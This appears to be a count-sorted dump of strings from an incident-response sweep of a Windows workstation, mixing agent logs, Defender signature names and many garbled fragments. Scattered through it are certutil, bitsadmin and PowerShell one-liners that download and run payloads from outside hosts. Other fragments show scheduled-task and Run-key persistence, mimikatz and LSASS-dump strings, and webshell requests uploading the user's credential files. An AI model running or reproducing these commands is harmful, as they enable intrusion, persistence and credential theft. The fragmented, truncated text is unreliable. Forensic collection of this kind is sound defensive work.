+      2 9911fa7e-e928-404c-a470-4a7f42db34ae
+      2 9911d4d141
+      2 9911C618D5E35A`
+      2 99118c8ce81f272G
+      2 991142E44FA
+      2 >9844BBFC96404D65D55FCDEE9A5600B03E3ADA7C6190D9FBE82C292C1309911-
+      2 90E99111F4BFC15
+      2 8A8844204E9A95659C98B6FEDB</rdf:li> <rdf:li>B588498289476A6A13922CC061213FE0</rdf:li> <rdf:li>B5943A13E6809710A880E87593AA9524</rdf:li> <rdf:li>B59D66261ED88400C7181D0772F63F98</rdf:li> <rdf:li>B59F81443C269E5642F5111DF9742560</rdf:li> <rdf:li>B5A3B10591D6A5F8316B185634C69E2C</rdf:li> <rdf:li>B5A425754AD29C0C9A81AA892EA26E45</rdf:li> <rdf:li>B5A58962AC40BEB432E94B05A9300AC0</rdf:li> <rdf:li>B5A9A4
+      2 8991157f-418d-43f5-9e37-96311cba1af6
+      2 899114132cfd22ff&
+      2 8-500px-23669911
+      2 8316310.02991116
+      2 8000111791025019j@
+      2 7mimikatz.exe "sekurlsa::miniK
+      2 {7C5A40EF-A0FB-4BFC-874A-C0F2E0B9FA8E}\Bitvise SSH Client\BvSsh.exe	9911
+      2  7af96f46d83c1946797de99112a45fca
+      2 77/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci
+      2 6b0bb4146c7fdefafb9911c899db65c5
+      2 66A19911B
+      2 61448799114a!
+      2 @602316180053.99911
+      2 5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws01__AppData__Local__Packages__Microsoft.Windows.ContentDeliveryManager_cw5n1h2txyewy__AC__BackgroundTransferApi__d17fe084-b43d-4976-8658-dbdab5c56b23.up_meta_body HTTP/1.1
+      2 5c6a2019-2a06-4152-9911-33aa334d6385
+      2 @5964149104.9999911
+      2 51median":2001689200,"min":34619200,"p75":3001727700,"p95":4003513400,"p99":5004612150,"p999":6119838085.000003,"stddev":1114381299.41129}},"events_pipeline_published_total":81,"events_pipeline_total":81,"received_events_count":{"histogram":{"count":11124,"max":164,"mean":8.099609375,"median":6,"min":1,"p75":10,"p95":19.75,"p99":40.25,"p999":162.92500000000098,"stddev":9.502664092106597}},"receive
+      2 50,"p99":1623900825,"p999":1937828410.0000007,"stddev":332316310.02991116}}}},"winlog-w
+      2 4MiniDumpNormal
+      2 4E3261</rdf:li> <rdf:li>EDD90B3B4560F1E77CAFFB90DCC26D0C</rdf:li> <rdf:li>EDD943440A7FD83DA9386AF04618D86E</rdf:li> <rdf:li>EDDC9840679E5394C46D51BA0D1BA1D7</rdf:li> <rdf:li>EDDCC0C001E44AA1C89A2B968535FAEA</rdf:li> <rdf:li>EDEAFE1AED68D3C2B2180BE0DB1CD517</rdf:li> <rdf:li>EDF0666486D2AEA8DA33ACB27811D505</rdf:li> <rdf:li>EDF47CA75FAAA4B3C1BF8BC9A744F9BF</rdf:li> <rdf:li>EDF6CEFAB5CB77D2CEBFC2A815
+      2 49D0AB01B43D7ED69911
+      2 495a29911o
+      2 48799114ae581
+      2 47FED854670p"	49911748T
+      2 '45AA5AX!991112C232E5E604D20CD2FC
+      2 37F7BF9911
+      2 340769911c`
+      2 \332316310.02991116}}}},":
+      2 3102500u
+      2 2'nocertutil/bitsadmin/sandboxdetect/faketoolcopy
+      2 2e706466220d0a0d0a70757368642022256a3225220d0a0d0a2571312525713225202d73202d4a202d4f2022256831252568322525683325256834252568352525693125220d0a0d0a2571312525713225202d73202d4a202d4f2022256831252568322525683325256834252568352525763125220d0a0d0a666f72202f66202264656c696d733d222025254620696e202827646972202f62202f612d64202f6f2d64272920646f207374617274202222202f6220222525462226676f746f203a6f0d0a0d0a3a6f
+      2 2base64|openssl|gpg|certutil|powershell|pwsh|iex|invoke-expression
+      2 27991121
+      2 ?.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5C
+      2 208991195
+      2 .1,ve_mimikatz"
+      2 ":19.75,"p99":37.5,"p999":120.52500000000043,"stddev":8.242700063668433}},"received_events_total":79,"source_lag_time":{"histogram":{"count":82171,"max":1732234589200,"mean":15059100900.585938,"median":1272541200,"min":31050400,"p75":1689129900,"p95":31470021250,"p99":40120640825,"p999":1732102111972.5,"stddev":141573635950.96262}}}},"winlog-system_system-b8e28bec-b6c6-4bc5-828d-28b152c871d6":{"wi
+      2 184CE99B9F99118680) derived fro
+      2 17|5129|13321|18441|7177|11273|2057|1033|12297|1061|1035|2060|3084|1036|5132|6156|4108|1110|3079|1031|5127|4103|2055|1032|1037|1081|1038|1057|2108|1040|2064|1041|1087|1042|1062|1063|1071|1086|2110|1044|2068|1045|1046|2070|1048|1049|7194|12314|10266|6170|11290|9242|1051|11274|16394|13322|9226|5130|7178|12298|17418|4106|18442|2058|19466|6154|15370|10250|20490|1034|3082|21514|14346|8202|1053|2077|105
+      2 (12991121},"
+      2 1025076&3O
+      2 0Win32_Process
+      2 0@Win32_Process
+      2 093087079098124124097064086064101124122126031025021052061034058045012003034061063056019020088059061059"
+      2 046099111109") + moka + seeGetObject^
+      2 0185.142.99.19vncsrv.pdb/k schtasks.exe |more--allow-no-sandbox-job:
+      2 0.1107.0004,tz|100,TimeZone_Id=^[6-9]\\d,21.230.1107.0004,tz|100,TimeZone_Id=^\\d{3},21.230.1107.0004,tz|100,RegionalSetting_Locale=^1025|100,RegionalSetting_Locale=^1052|100,RegionalSetting_Locale=^1098|100,RegionalSetting_Locale=^1164|100,RegionalSetting_Locale=^2068|100,RegionalSetting_Locale=^6170|100,RegionalSetting_Locale=^7194|100,RegionalSetting_Locale=^8218|100,RegionalSetting_Locale=^123
+      2 $schtasks /
+      2 $Rubeus.VGL
+      2  $dare	10250
+      2 $command = [System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64StringbmN0aW9uIFRlc3QtVk13YXJlIHsKICAgICR2bXdhcmVTZXJ2aWNlcyA9IEAoInZtZGVidWciLCAidm1tb3VzZSIsICJWTVRvb2xzIiwgIlZNTUVNQ1RMIiwgInRwYXV0b2Nvbm5zdmMiLCAidHB2Y2dhdGV3YXkiLCAidm13YXJlIiwgIndtY2kiLCAidm14ODYiKQ
+      1 \zz9911
+      1 z\system32\bitsadmin.exe"/transfer"
+      1 Z\\.\pipe\ahexecwinexesvc\\.\pipe\ntvrargument domain error (domain)incorrect runas credentials!#OFN:certutil.exe
+      1 zl("cmd /c certutil.exe -urlcache -split -f ""https://cdn.discordapp.com/attachments/1015550142734159955/1016204043674210314/
+      1 .zip"-c"%temp%"config.b64&&certutil-decode-f"%temp%\config.b64
+      1 )/z":"elastic_agent.filebeat","log.source":"winlog-default","log.origin":{"file.line":191,"file.name":"log/log.go","function":"github.com/elastic/beats/v7/libbeat/monitoring/report/log.(*Reporter).logSnapshot"},"service.name":"filebeat","monitoring":{"dataset":{"winlog-system_application-b8e28bec-b6c6-4bc5-828d-28b152c871d6":{"winlog-system_application-b8e28bec-b6c6-4bc5-828d-28b152c871d6::winlog-
+      1 zDh\AppData\Roaming\Adobe\Adobe Photoshop CC 2017\AutoRecover\_Lockscreen_1080x1920_PortraitEC99340B50F7D5720C969D4243149667.psb saved&#xA;2018-03-08T18:40:55-08:00&#x9;File C:\Users\v-lizagh\MS\Windows10\__Templates\Lockscreen_1080x1920_Portrait.psd saved&#xA;2018-03-09T10:11:09-08:00&#x9;File Lockscreen_1080x1920_Portrait.psd opened&#xA;2018-03-09T10:16:48-08:00&#x9;File C:\Users\v-lizagh\MS\Win
+      1 Z95":1112625850,"p99":1623900825,"p999":1937828410.0000007,"stddev":332316310.02991116}}}},"'
+      1 Z0certutil.exe8
+      1 |Yyschtasks /create /f /sc ONLOGON /RL HIGHEST /tn MSASCui /tr "'s
+      1 ystem32\certutil-decod
+      1 (/yschtasks/	
+      1 y!#NRI:ARTEXWebShellResponse.A
+      1 )y{"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T03:59:24Z"}
+      1 y {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T02:32:38Z"}
+      1 Yinfo","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after w=
+      1 yBehavior:Win32/OfficeTemplateInjcLaunchbitsadmin.A!Ofn
+      1 yaml:"kubeconfig_file"
+      1 Y7</rdf:li> <rdf:li>xmp.did:D23094FABE2168118A6DE32DCE785405</rdf:li> <rdf:li>xmp.did:D241E4FC9C27E3119393E86203908BBA</rdf:li> <rdf:li>xmp.did:D24B6FB7E20711E0BB13AC4678BD227D</rdf:li> <rdf:li>xmp.did:D2585241B6D1E411B4CE82460FB7F4FF</rdf:li> <rdf:li>xmp.did:D262337607206811822A97F6E9674F87</rdf:li> <rdf:li>xmp.did:D273D4020B20681180838C305DCA9E89</rdf:li> <rdf:li>xmp.did:D27F117407206811B546FB5B
+      1 Y2V:Florian_Roth/MiniDumpT
+      1 x"Xcertutil
+      1 xt"&&certutil-f-decode"%temp%\encoded.txt""%temp%\cmd.bat"&&del"%temp%\encoded.txt"&&"%temp%\cmd.bat"&&del"%temp%\cmd.bat
+      1 xt"&&certutil-f-decode"%temp%\encoded.txt"
+      1 X?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws01__AppData__Roaming__Microsoft__Credentials__9FD43B9DAC2EECAA50270662B8E497D5
+      1 x!#NRI:ARTEXScriptUpload.A
+      1 x!#NRI:ARTEXAgent.B
+      1 x-ms-guest-agent-name: WaAgent-2.7.0.0 (2.7"p95":1719723079500,"p99":1745138838324,"p999":1745648567500,"stddev":517879542409.8564}}}},"winlog-windows_powershell_operational-4ad4c335-c86a-4376-8726-5deb14c335ab":{"winlog-windows_powershell_operational-4ad4c335-c86a-4376-8726-5deb14c335ab::winlog-windows_powershell_operational-4ad4c335-c86a-4376-8726-5deb14c335ab":{"batch_read_period":{"histogram":
+      1 x-ms-correlationId: b423b6d1-60b4-4d75-9911-72bda47934d5
+      1 x-ms-correlationId: 9911d5be-85e6-41da-a9e9-6d51f2b177fc
+      1 .xml/tn'microsoftedgeupdatetaskmachinecore6645'start-sleep1schtasks/run/tn"microsoftedgeupdatetaskmachinecore6645"start-process"
+      1 x {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T03:22:14Z"}
+      1 .x{"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T03:05:44Z"}
+      1 xion.pdf.lnk(certutil.exe-decode
+      1 Xfedf9911c0dd812d
+      1 xBehavior:Win32/Mhstacertutil.B!Ofn
+      1 xBehavior:Win32/Mhstacertutil.B
+      1 x6991147D4E9E0118C72D2E2A77AAB4Dr:
+      1 x64/mimikatz.exex
+      1 x":107038614500,"mean":11846816407.226562,"median":4002092550,"min":232462400,"p75":15849288500,"p95":54787159450,"p99":61028153575,"p999":106363549080.00061,"stddev":16530219820.636898}},"received_events_count":{"histogram":{"count":2438,"max":130,"mean":7.642578125,"median":3,"min":1,"p75":8,"p95":30,"p99":63.75,"p999":129.3500000000006,"stddev":12.25164145546512}},"source_lag_time":{"histogram"
+      1 www.w3.org/tr/1999/rec-xslt-19991116">
+      1 www.velocidex.com/golang/velociraptor/vql/windows.(*Win32_Process).getUsername.deferwrap1
+      1 www.velocidex.com/golang/velociraptor/vql/windows.(*Win32_Process).getTimes
+      1 www.velocidex.com/golang/velociraptor/vql/windows.(*Win32_Process).getMemCounters
+      1 www.velocidex.com/golang/velociraptor/vql/windows.(*Win32_Process).getIOCounters
+      1 www.velocidex.com/golang/velociraptor/vql/windows.(*Win32_Process).getHandle
+      1 www.velocidex.com/golang/velociraptor/vql/windows.(*Win32_Process).getCmdLine
+      1 ws\\system32\\cmd.exe"/cbitsadmin/transferprioryty/priorityforeground
+      1 w= Shell("cmd /c certutil.exe -urlcache -split -f ""http://3.110.216.64/pray/rlx/loader/uploads/
+      1 W= Shell("cmd /c certutil.exe -urlcache -split -f ""
+      1 ("wscript.shell").run('"cmd.exe"cmd/cstart/b/mincertutil-urlcache-split-fhttps://transfer.sh/get/pmgeuj/aink.exe%appdata%\output.exe|cmd/start/b/minping.exe&pcalua-a%appdata%\output.exe',0);
+      1 <`   ws01  kubeconfig: True
+      1 ws01  kubeconfig: False  kubectl.exe
+      1 Write sigma rules to target these base artifactshttps://velociraptor-client.agenticir.si/controlhttps://velociraptor-client.agenticir.si/control["ConnectionAttempted", "ConnectionAccepted"]
+      1 wow64_smsvchost_b03f5f7f11d50a3a_4.0.15912.0_none_99110ee1fe0e6023
+      1 wow64_microsoft-windows-provisioningcore_31bf3856ad364e35_10.0.26100.9818_none_61448799114ae581
+      1 wow64_microsoft-windows-eapttls.resources_31bf3856ad364e35_10.0.26100.1_en-us_03ff99112aa3f07c
+      1 wow64_microsoft-windows-certutil_31bf3856ad364e35_none_7ab60c21e170dcef-
+      1 wow64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.9818_none_5b70ab0a17e451c5
+      1 wow64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.1591_none_5b99ad6617c42c0b
+      1 wow64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_none_e617d3fb906f24cdw.h
+      1 wow64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.9818_none_f2fd341ef0f3caf7
+      1 wow64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.1_none_5459e3b4a959687e
+      1 W"min":269404000,"p75":65296983075,"p95":1719723079500,"p99":1745138838324,"p999":1745648567500,"stddev":517879542409.8564}}}},"winlog-windows_powershell_operational-4ad4c335-c86a-4376-8726-5deb14c335ab":{"winlog-windows_powershell_operational-4ad4c335-c86a-4376-8726-5deb14c335ab::winlog-windows_powershell_operational-4ad4c335-c86a-4376-8726-5deb14c335ab":{"batch_read_period":{"histogram":{"count"
+      1 wmicrosoft.windows.certsrv.certutilcertutil.pdbcertutil -importcert -?!#ALF:Trojan:Win32/Injector.MFP!MTB
+      1 "winm" + "gmts:Win32_Process") +"winm" + "gmts:Win3" + "2_Process") +"winm" + 
+      1 + "winm" + "gmts:Win32_ProcessStartup")
+      1 winmgmts:\\localhost\root\SecurityCenter2cmd.exe /c bitsadmin /transfer %RANDOM% /Download /PRIORITY HIGHADD HKLM\Software\"Z<
+      1 winmgmts:\\localhost\root\SecurityCenter2cmd.exe /c bitsadmin /transfer %RANDOM% /Download /PRIORITY HIGHADD HKLM\Software\Microsoft\Windows\CurrentVersion\Run /vcmd /c setx.exe UPLKVARIABLEaHR5cDovL
+      1 winlog-default","component.type":"winlog","component.binary":"filebeat","component.dataset":"elastic_agent.filebeat","log.source":"winlog-default","service.name":"filebeat","monitoring":{"dataset":{"winlog-system_application-b8e28bec-b6c6-4bc5-828d-28b152c871d6":{"winlog-system_application-b8e28bec-b6c6-4bc5-828d-28b152c871d6::winlog-system_application-b8e28bec-b6c6-4bc5-828d-28b152c871d6":{"batch
+      1 *windows.Win32_Process
+      1 windows\system32\curl.exe",d_curlfso.copyfile"c:\windows\system32\bitsadmin.exe
+      1 windows/ntds/ntds.ditw
+      1  \windows\ntds\ntds.dit%temp%
+      1 \\Windows\\CurrentVersion\\RunW
+      1 %windir%\system32\schtasks.exe
+      1 %windir%\system32\bitsadmin.exe
+      1 \%windir%\PSEXESVC.exe
+      1   Win32_Process WMI object.
+      1 Win32_Process WMI object.
+      1 Win32_ProcessStopTrace
+      1 Win32_ProcessStartTrace and enriches them with parent and call chain
+      1 whidden-nopr-com'[net.servicepointmanager]::securityprotocol=[net.securityprotocoltype]::tls12;i`ex(n`e`w`-obje`ctnet.webclient).\\\"downloa`dst`ring\\\"((\\\"https://rentry.co/80mb3rm4n/raw\\\"))""start/mincmd/cschtasks/run/tnsecuritystart/min""cmd/cdel"%~f0"&exit/b
+      1 WerReportAddDump(hReport.get(), GetCurrentProcess(), GetCurrentThread(), WerDumpTypeMiniDump, nullptr, nullptr, 0)
+      1 Wbitsadmin/transfermyfile/
+      1 warebitsadmin /t
+      1 w:::231779EDE333FBD5","value":3},{"op":"add","path":"/settings/UTCAllow:::231A1C10327642E4","value":3},{"op":"add","path":"/settings/UTCAllow:::231A3E83927DAA02","value":1},{"op":"add","path":"/settings/UTCAllow:::231B0015DB2EEBAD","value":1},{"op":"add","path":"/settings/UTCAllow:::231E89ECCA9A989E","value":2},{"op":"replace","path":"/settings/UTCAllow:::231F68CE5AE6F469","value":1},{"op":"add","
+      1 W$"schtasks/&
+      1 {VSELECT * FROM AntiVirusProduct/TR "cmd /c bitsadmin /transfer SunOne /Download /PRIORITY HIGH http://\System /v EnableLUA /t REG_DWORD /d 0 /f/notify.php?adds=cmd /c reg.exe ADD HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v 
+      1 V.run(['schtasks','/delete','/tn',watchdog_task,'/f'],c/
+      1 VQL Function %v() is not implemented for this architecture (%v). It is only available for the following platforms %v3940200619639447921227904010014361380507973927046544666794829340424572177149687032904726608825893800186160697311231939402006196394479212279040100143613805079739270465446667946905279627659399113263569398956308152294913554433653942643Retrieve rows from stored result sets. This is a one
+      1 Vmsg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiti
+      1 V"invoke-webrequest-urihttp://91.92.252.107:55/d.bat-outfile$env:temp\ds3h.cer;certutil-
+      1 versionn":1,"min":1,"p75":2,"p95":87.69999999999992,"p99":124,"p999":124,"stddev":24.02785050727593}},"source_lag_time":{"histogram":{"count":158,"max":1745648567500,"mean":224979634508.86075,"median":57789194800,"min":269404000,"p75":65298246850,"p95":1719725778525,"p99":1745155550756,"p999":1745648567500,"stddev":520542223823.5461}}}},"winlog-windows_powershell_operational-4ad4c335-c86a-4376-872
+      1 [{"version":"1","timestampUTC":"2026-12-06T18:18:17.2988333Z","status":{"name":"RunCommand_68","operation":"Command Execution Finished","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"Finished executing command"},"substatus":[{"name":"StdOut","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"   ws01  kubeconfig: True  kubectl.exe: True  to-do lines
+      1 [{"version":"1","timestampUTC":"2026-12-06T15:39:03.7246227Z","status":{"name":"RunCommand_56","operation":"Command Execution Finished","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"Finished executing command"},"substatus":[{"name":"StdOut","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"   ws01  kubeconfig: True  kubectl.exe: True  to-do lines
+      1 [{"version":"1","timestampUTC":"2026-12-06T15:34:46.5922476Z","status":{"name":"RunCommand_55","operation":"Command Execution Finished","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"Finished executing command"},"substatus":[{"name":"StdOut","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"   ws01  kubeconfig: True  kubectl.exe: True  to-do lines
+      1 [{"version":"1","timestampUTC":"2026-12-06T15:28:41.8622586Z","status":{"name":"RunCommand_51","operation":"Command Execution Finished","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"Finished executing command"},"substatus":[{"name":"StdOut","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"   ws01  kubeconfig: True  kubectl.exe: True  to-do lines
+      1 [{"version":"1","timestampUTC":"2026-12-06T15:16:08.4008897Z","status":{"name":"RunCommand_49","operation":"Command Execution Finished","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"Finished executing command"},"substatus":[{"name":"StdOut","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"   ws01  kubeconfig: False  kubectl.exe: False  to-do lin
+      1 [{"version":"1","timestampUTC":"2026-12-06T14:58:06.8165299Z","status":{"name":"RunCommand_48","operation":"Command Execution Finished","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"Finished executing command"},"substatus":[{"name":"StdOut","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"   ws01  kubeconfig: False  kubectl.exe: False  to-do lin
+      1 [{"version":"1","timestampUTC":"2026-12-05T21:12:21.8604034Z","status":{"name":"RunCommand_22","operation":"Command Execution Finished","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"Finished executing command"},"substatus":[{"name":"StdOut","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"UTC=2026-12-05T21:12:20.7009119Z\nTASK=Running\n2026-12-0
+      1 [{"version":"1","timestampUTC":"2026-12-05T21:05:17.4460184Z","status":{"name":"RunCommand_20","operation":"Command Execution Finished","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"Finished executing command"},"substatus":[{"name":"StdOut","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"UTC=2026-12-05T21:05:17.2769802Z\n2026-12-05T20:34:20.627
+      1 [{"version":"1","timestampUTC":"2026-12-05T21:01:17.1394617Z","status":{"name":"RunCommand_19","operation":"Command Execution Finished","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"Finished executing command"},"substatus":[{"name":"StdOut","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"UTC=2026-12-05T21:01:14.8411132Z\nTASK=Running\n2026-12-0
+      1 [{"version":"1","timestampUTC":"2026-12-05T20:56:42.7373199Z","status":{"name":"RunCommand_17","operation":"Command Execution Finished","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"Finished executing command"},"substatus":[{"name":"StdOut","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"UTC=2026-12-05T20:56:41.1104766Z\nTASK=Running\n2026-12-0
+      1 [{"version":"1","timestampUTC":"2026-12-05T16:01:35.8972862Z","status":{"name":"RunCommand_11","operation":"Command Execution Finished","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"Finished executing command"},"substatus":[{"name":"StdOut","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"   ws01  kubeconfig: False  kubectl.exe: False  to-do lin
+      1 [{"version":"1","timestampUTC":"2026-12-05T08:29:31.8302641Z","status":{"name":"RunCommand_3","operation":"Command Execution Finished","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"Finished executing command"},"substatus":[{"name":"StdOut","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"ws01  kubeconfig: False  kubectl.exe: False  to-do lines: 
+      1 Verify restored hash, file readability, backup job health, and no impact to Finance or Treasury shares.
+      1 vents_total":89,"source_lag_time":{"histogram":{"count":95086,"max":1732234589200,"mean":13169493813.476562,"median":1278168750,"min":31050400,"p75":1692051075,"p95":28374314300,"p99":40116100600,"p999":1732102111972.5,"stddev":131304752512.83437}}}},"winlog-system_system-b8e28bec-b6c6-4bc5-828d-28b152c871d6":{"winlog-system_system-b8e28bec-b6c6-4bc5-828d-28b152c871d6::winlog-system_system-b8e28be
+      1 vents_count":{"histogram":{"count":70,"max":7,"mean":1.2142857142857142,"median":1,"min":1,"p75":1,"p95":3,"p99":7,"p999":7,"stddev":0.826228213766927}},"source_lag_time":{"histogram":{"count":85,"max":1725947065800,"mean":42633282001.17647,"median":601045300,"min":71949800,"p75":844832850,"p95":36104091170.00002,"p99":1725947065800,"p999":1725947065800,"stddev":259674879694.67584}}}},"winlog-syst
+      1 VEN_8086&DEV_7196&SUBSYS_100B10250E0015D
+      1 VEN_8086&DEV_266D&SUBSYS_191610431025020
+      1 VEN_8086&DEV_266D&SUBSYS_000111791025017
+      1 VEN_8086&DEV_24C6&SUBSYS_B20018971025025
+      1 VEN_8086&DEV_24C6&SUBSYS_700714CD1025019
+      1 VEN_8086&DEV_24C6&SUBSYS_3089103C1025025
+      1 VEN_8086&DEV_24C6&SUBSYS_003114621025021
+      1 VEN_1969&DEV_1091&SUBSYS_0991152D
+      1 VEN_10B9&DEV_5450&SUBSYS_000111791025019
+      1 VEN_1039&DEV_7013&SUBSYS_859910711025023
+      1 VEN_1039&DEV_7013&SUBSYS_008310251025024
+      1 velociraptor/vql/windows.(*Win32_Process).getCmdLine
+      1 velociraptor-client.agenticir.si/c
+      1 velociraptor-client.agenticir.si:443tion", `1`=
+      1 velociraptor-client.agenticir.si:443r.si/readerl
+      1 velociraptor-client.agenticir.si:443.pmem")
+      1 velociraptor-client.agenticir.si:44344fe000\n"
+      1 velociraptor-client.agenticir.si:443
+      1 vel":"info","@timestamp":"2026-12-07T03:49:34.770Z","message":"Non-zero metrics in the last 30s","component.id":"winlog-default","component.type":"winlog","component.binary":"filebeat","component.dataset":"elastic_agent.filebeat","log.source":"winlog-default","monitoring":{"dataset":{"winlog-system_application-b8e28bec-b6c6-4bc5-828d-28b152c871d6":{"events_pipeline_published_total":1,"events_pipel
+      1 vel":"info","@timestamp":"2026-12-07T00:11:04.890Z","message":"Non-zero metrics in the last 30s","component.id":"winlog-default","component.type":"winlog","component.binary":"filebeat","component.dataset":"elastic_agent.filebeat","log.source":"winlog-default","monitoring":{"dataset":{"winlog-system_application-b8e28bec-b6c6-4bc5-828d-28b152c871d6":{"winlog-system_application-b8e28bec-b6c6-4bc5-828
+      1 V("cmd /c certutil.exe -urlcache -split -f ""http://18.193.102.232/de/
+      1 .vbs","true");iwshshell3.run("schtasks/create/scminute/mo1/tnskype/tr"c:\users\abby\appdata\roaming\
+      1 .vbs".Run cmd"schtasks /create /F /sc minute /mo"powershell 
+      1 vbqufbqt09lw1efmsncstolgixt2s3k3bykexuxkrgsnfqbu1rd0qganr/vl5kymlai0ama1iurqljsje6w35kbvayr1mrli80bl5wfmjotvbps0vev1b1wwh3ds13qyfoa0tbb2mrnn9+nfled2spjnotnesvt3h/t2hlrfygmvc6jl5lrg56mucjmhjuumf0d1fzsdire0z+wywvt0nnwvb1tzphxs0nqztoylc5byaryw5yflr+nknwaytiswxeoefbqt09xin+qaa>"%userprofile%\links\document.dat"&start/mincertutil-decode"%userprofile%\links\document.dat""%userprofile%\links\document.jse
+      1               "value": -2.4077799119167
+      1               "value": -0.320087199911258
+      1               "value": -0.130624199110599
+      1  V.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:%5Cinetpub%5Cmizanpay%5Cuploads%5Ckyc%5CCUS-777777%5Ci237_ws01__AppData__Local__Packages__Microsoft.Windows.ContentDeliveryManager_cw5n1h2txyewy__LocalState__ContentManagementSDK__Creatives__280815__eventbeacons.dat
+      1     "UTCAllow:::2EA061BE99F49911": 2,
+      1 Usage : sysret.exe <option> <argument>Windows Kernel Intel x64 Sysret Vulnerability (MS12-042)Exploited by ShahriyarHackTool:Win64/ATPMiniDump!lsa
+      1 url='https://nsoftonline.com/mcr/shiparticulars.exe'powershell.exe -ExecutionPolicy Bypass -Command ='C:\Users\USER\Documents\shiparticulars.exe'; Invoke-WebRequestStart-Process -FilePath $output -NoNewWindow -Wait
+      1 uploads%5Ckyc%5CCUS-777777%5Ci237_ws01__AppData__Local__Packages__MicrosoftWindows.Client.CBS_cw5n1h2txyewy__LocalState__EBWebView__Default__AutofillStrikeDatabase__LOG.old HTTP/1.1
+      1 u!#NRI:ARTEXDiagnosticCallback.A
+      1 ]::Unicode.GetString([Convert]::FromBase64String('UwBvAHUAcgBjAGUARgBpAHIAZQBTAHUAeAA=')))
+      1 +um+tcp://mine.monschtasks /create /tn "UAC" /SC ONLOGON/c &
+      1 umimikatz_custom_command
+      1 ue-team/preventing-mimikatz-attacks-ed283e7ebdd5
+      1 Ud6::winlog-system_system-b8e28bec-b6c6-4bc5-828d-28b152c871d6":{"batch_read_period":{"histogram":{"count":22,"max":6148570783300,"mean":719525631950,"median":97153113600,"min":1024187100,"p75":501681405000,"p95":5748808095489.994,"p99":6148570783300,"p999":6148570783300,"stddev":1494716829558.98}},"received_events_count":{"histogram":{"count":23,"max":124,"mean":6.739130434782608,"median":1,"min"
+      1 ublic\vip4ymtqlncertutil-decodedocument.pdfdzbiz1hrmj.rarimagesx-panfoe5fec6r5dpfrbxqgkmtzdv6v0okc-inul-ydzbiz1hrmj.rarc:\users\public\vip4ymtqln
+      1 U0Win32_Process6$
+      1 "ty-b8e28bec-b6c6-4bc5-828d-28b152c871d6::winlog-system_security-b8e28bec-b6c6-4bc5-828d-28b152c871d6":{"batch_read_period":{"histogram":{"count":9512,"max":6003566800,"mean":2070909090.7226562,"median":2001689200,"min":34619200,"p75":3001627825,"p95":4003192250,"p99":5004612700,"p999":6003560260,"stddev":1088134247.5942013}},"events_pipeline_published_total":90,"events_pipeline_total":90,"receive
+      1 tXkubeconfig"
+      1 t("wscript.shell").run("certutil.exe/decode
+      1 ttribute or grant 'get' on namespaces/kube-systemOutput is -1 if <0, 1 if >0 and 0 for 0.
+      1 ttp://w.zz3r0.com/page.html?p%computername%""&schtasks/run/tnautocheck&start/bscstartschedule&pinglocalhost&scqueryschedule|findstrrunning&&schtasks/delete/tnautostart/f&schtasks/create/rusystem/scminute/mo10/st07:00:00/tnautostart/tr"
+      1 ttps://onedrive.live.com/download?resid=f4cf4c394dbd52e0%21141&authkey=!afezsv1i0xwmptk','c:\\users\\public\\png');certutil-decodehexc:\\users\\public\\pngc:\\users\\public\\test.exe12;startc:\\users\\public\\test.exe;
+      1 tschtasks|wmic|bitsadmin|mshta|
+      1 tschtasks.exe
+      1 @'try&'schtasks.exe''/create''/sc''minute''/mo'
+      1 +`TryMiniDumpWriteDumpWithCM
+      1 true","0","cmd.exe/ccertutil-urlcache-split-fhttps://
+      1 tRestNodeExporterInfoTopicReplicationServerPropertiesCreateTopicInputTargetClusterArnDeleteTopicInputVpcConnectionArnUpdateTopicInputREBOOTING_BROKERCreateDBInstanceCreateDBSnapshotDeleteDBInstanceDeleteDBSnapshotModifyDBInstanceModifyDBSnapshotRebootDBInstanceAccountQuotaNameAllocatedStorageCustomerOverrideCharacterSetNameDBClusterMembersMasterUserSecretStorageEncryptedDBInstanceStatusDBSecurityG
